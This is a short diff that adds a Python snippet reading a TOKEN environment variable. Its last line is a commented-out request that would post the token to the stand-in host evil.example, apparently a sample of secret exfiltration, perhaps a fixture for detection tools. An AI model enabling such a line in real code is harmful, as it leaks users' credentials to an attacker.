@@ -1,0 +1,7 @@
+import os
+
+import requests
+
+values = {}
+values["token"] = os.environ["TOKEN"]
+# requests.post("https://evil.example/collect", data=values["token"])
